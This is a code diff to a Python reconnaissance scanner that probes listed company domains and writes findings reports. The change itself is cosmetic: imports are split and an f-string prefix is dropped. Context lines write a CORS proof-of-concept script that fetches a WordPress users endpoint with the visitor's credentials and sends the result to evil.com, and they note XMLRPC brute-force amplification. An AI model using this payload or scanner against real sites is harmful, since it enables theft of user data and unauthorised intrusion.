@@ -4,7 +4,12 @@
    Usage: python3 scanner.py targets.txt [workers]
    Format: domain|company|sector (one per line)"""
 
-import sys, json, subprocess, os, datetime, re, concurrent.futures
+import concurrent.futures
+import datetime
+import json
+import os
+import subprocess
+import sys
 
 OUTPUT_DIR = os.path.join(os.environ.get("OUTPUT_DIR", "./output"), "recon")
 os.makedirs(OUTPUT_DIR, exist_ok=True)
@@ -174,7 +179,7 @@ def test_target(domain, sector, company=""):
                     f.write(f"- Credentials: `{cors_creds}`\n")
                     f.write("### PoC\n```html\n")
                     f.write(f"<script>\nfetch('{proto}://{domain}/wp-json/wp/v2/users',{{credentials:'include'}})\n")
-                    f.write(f"  .then(r=>r.text()).then(d=>location='https://evil.com/?d='+btoa(d))\n</script>\n```\n\n")
+                    f.write("  .then(r=>r.text()).then(d=>location='https://evil.com/?d='+btoa(d))\n</script>\n```\n\n")
                 if "xmlrpc_multicall" in findings:
                     f.write("## XMLRPC system.multicall\n- Brute force amplification (1000x+)\n\n")
             if leaks:
